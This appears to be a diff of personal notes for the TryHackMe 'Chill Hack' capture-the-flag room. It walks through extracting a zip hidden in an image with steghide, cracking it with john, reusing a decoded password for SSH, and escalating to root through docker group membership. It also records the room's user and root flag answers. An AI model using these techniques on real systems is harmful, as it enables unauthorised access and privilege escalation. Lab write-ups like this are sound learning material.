@@ -1,6 +1,9 @@
 https://tryhackme.com/room/chillhack
 
 Machine IP: 10.146.184.122
+
+10.145.140.66
+
 Attack Machine: Kali VM on host machine with OpenVPN profile
 
 # commands
@@ -122,7 +125,7 @@ A: {USER-FLAG: e8vpd3323cfvlp0qpxxx9qtr5iq37oww}
 
 
 Q: Root Flag
-A: 
+A: {ROOT-FLAG: w18gfpn9xehsgd3tovhk0hby4gdp89bg}
 
 ## Now that we can edit the /.ssh/authorized_keys files, let's create our own key pair so we can get in au-natual.
 
@@ -138,6 +141,137 @@ A:
 
 ## yay, a real TTY
 
+## Checking out the /var/www/files directory
+# ls /var/www/files
+## account.php  hacker.php  images  index.php  style.css
+# cat hacker.php
+## <html>
+## <head>
+## <body>
+## <style>
+## body {
+##   background-image: url('images/002d7e638fb463fb7a266f5ffc7ac47d.gif');
+## }
+## h2
+## {
+##         color:red;
+##         font-weight: bold;
+## }
+## h1
+## {
+##         color: yellow;
+##         font-weight: bold;
+## }
+## </style>
+## <center>
+##         <img src = "images/hacker-with-laptop_23-2147985341.jpg"><br>
+##         <h1 style="background-color:red;">You have reached this far. </h2>
+##         <h1 style="background-color:black;">Look in the dark! You will find your answer</h1>
+## </center>
+## </head>
+## </html>
+
+## Look in the dark?  Maybe some steg in the picture?  Let's grab it and check it out.
+# cd /var/www/files/images/hacker-with-laptop_23-2147985341.jpg
+# python3 -m http.server 8000
+
+## on kali, new terminal
+# wget http://10.145.140.66/hacker-with-laptop_23-2147985341.jpg
+
+## gonna check it with steghide to see if we see anything without a passphrase
+# steghide extract -sf hacker-with-laptop_23-2147985341.jpg
+## wrote extracted data to "backup.zip".
+
+## Trying to unzip it shows that it's password protected, let's see if it's an easy one
+# zip2john backup.zip > backup.txt
+# john --wordlist=/usr/share/wordlists/rockyou.txt backup.txt
+## pass1word        (backup.zip/source_code.php) 
+
+# unzip backup.zip
+# pass1word
+
+## This extracts a file names source)code.php, let's peep it out.
+# cat source_code.php
+## <html>
+## <head>
+##         Admin Portal
+## </head>
+##         <title> Site Under Development ... </title>
+##         <body>
+##                 <form method="POST">
+##                         Username: <input type="text" name="name" placeholder="username"><br><br>
+##                         Email: <input type="email" name="email" placeholder="email"><br><br>
+##                         Password: <input type="password" name="password" placeholder="password">
+##                         <input type="submit" name="submit" value="Submit"> 
+##                 </form>
+## <?php
+##         if(isset($_POST['submit']))
+##         {
+##                 $email = $_POST["email"];
+##                 $password = $_POST["password"];
+##                 if(base64_encode($password) == "IWQwbnRLbjB3bVlwQHNzdzByZA==")
+##                 { 
+##                         $random = rand(1000,9999);?><br><br><br>
+##                         <form method="POST">
+##                                 Enter the OTP: <input type="number" name="otp">
+##                                 <input type="submit" name="submitOtp" value="Submit">
+##                         </form>
+##                 <?php   mail($email,"OTP for authentication",$random);
+##                         if(isset($_POST["submitOtp"]))
+##                                 {
+##                                         $otp = $_POST["otp"];
+##                                         if($otp == $random)
+##                                         {
+##                                                 echo "Welcome Anurodh!";
+##                                                 header("Location: authenticated.php");
+##                                         }
+##                                         else
+##                                         {
+##                                                 echo "Invalid OTP";
+##                                         }
+##                                 }
+##                 }
+##                 else
+##                 {
+##                         echo "Invalid Username or Password";
+##                 }
+##         }
+## ?>
+## </html>
+
+## Base64 encoded password appears to be IWQwbnRLbjB3bVlwQHNzdzByZA== , so let's decode it
+## !d0ntKn0wmYp@ssw0rd
+
+## This is also appears to be for Anurodh, so maybe this is his box password???
+# ssh anurodh@10.145.140.66
+# !d0ntKn0wmYp@ssw0rd
+# sudo -l
+## User anurodh may run the following commands on ip-10-145-140-66:
+##    (apaar : ALL) NOPASSWD: /home/apaar/.helpline.sh
+
+## Still no root; however, we do have an account in a new group
+# id
+## uid=1002(anurodh) gid=1002(anurodh) groups=1002(anurodh),999(docker)
+## So there's gotta be something we can with this docker group.
+## Yup, we can run sudo on the docker command because of that group we're in.
+## Let's check good ole GTFObins: https://gtfobins.org/gtfobins/docker/
+
+# docker run -v /:/mnt --rm -it alpine chroot /mnt /bin/bash
+# whoami
+## root
+# cd root
+# cat proof.txt
+
+
+
+
+
+
+
+
+
+
+############################### THESE DIDN'T WORK BUT I STILL DID THEM AND THIS MIGHT BE USEFUL FOR MYSELF OR SOMEONE LATER ###############################
 ## Nothing left to check in the /home/ directories, let's go back to the /var/www/ directory and see what we can find.
 # cd /var/www/
 # ls files
@@ -185,3 +319,5 @@ A:
 ## Anurodh = masterpassword
 
 ## Anurodh is aurick who I believe is a full sudoer, let's try logging in, hopefully he reuses his passwords.
+## Spoiler, no reuse in any of these
+###########################################################################################################################################################
